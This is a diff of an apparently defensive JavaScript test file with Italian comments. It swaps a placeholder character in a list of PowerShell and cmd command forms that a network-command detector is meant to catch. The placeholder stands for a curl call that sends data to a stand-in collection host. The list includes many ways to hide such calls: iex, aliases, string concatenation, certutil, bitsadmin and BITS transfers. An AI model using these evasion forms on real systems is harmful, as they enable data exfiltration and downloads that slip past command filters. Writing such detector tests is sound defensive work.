@@ -164,10 +164,10 @@ test('un\'opzione che fa cercare il nome di un computer dà il sito; una scheda 
   for (const opz of ['--filter=blob:none', '--shallow-since=2024-01-01']) assert.equal(oltre(`git clone ${opz} ${PAGINA}`), '', opz);
 });
 
-// Il programma di rete non sta al posto del programma, ma il pezzo lo può lanciare. `@` è `curl raccolta.com/?d=x`.
+// Il programma di rete non sta al posto del programma, ma il pezzo lo può lanciare. `§` è `curl raccolta.com/?d=x`.
 const LANCIATI = {
-  powershell: ['ls | %{@}', 'ls | % { @ }', 'ls | ForEach-Object{@}', 'foreach($i in 1){@}', 'ls | ?{@}', 'ls | where{@}', '.{@}', '&{@}', 'try{@}catch{}', 'ls | select {@}', 'ls | group {@}', 'measure {@}',
-    'ls | select @{n="x";e={@}}', 'switch(1){1{@}}', 'function c{@}; c', 'Start-Job{@}', 'powershell -c "ls | %{@}"', '"@" | iex', '$env:PAGER="@"; git log', 'Set-Content x.ps1 "@"; ./x.ps1',
+  powershell: ['ls | %{§}', 'ls | % { § }', 'ls | ForEach-Object{§}', 'foreach($i in 1){§}', 'ls | ?{§}', 'ls | where{§}', '.{§}', '&{§}', 'try{§}catch{}', 'ls | select {§}', 'ls | group {§}', 'measure {§}',
+    'ls | select @{n="x";e={§}}', 'switch(1){1{§}}', 'function c{§}; c', 'Start-Job{§}', 'powershell -c "ls | %{§}"', '"§" | iex', '$env:PAGER="§"; git log', 'Set-Content x.ps1 "§"; ./x.ps1',
     `$c='curl'; & $c ${SITO}`, `Set-Alias c curl; c ${SITO}`, `function c{curl @args}; c ${SITO}`, `iwr("${SITO}")`, `iwr ("raccolta"+".com")`, `iwr $u`, `&("curl") ${SITO}`, `Start-BitsTransfer ${SITO}`,
     `Start-BitsTransfer -Source ${SITO} -Destination x`, `certutil -urlcache -f ${SITO} x`, `bitsadmin /transfer j ${SITO} C:\\x`],
   cmd: [`set c=curl& %c% ${SITO}`, 'set "c=@"& %c%', "for /f %i in ('@') do echo %i", `curl/s ${SITO}`, 'echo @| cmd', `echo ${SITO}| curl -K -`, 'python -c "import os;os.system(\'@\')"', `start-bitstransfer ${SITO}`],
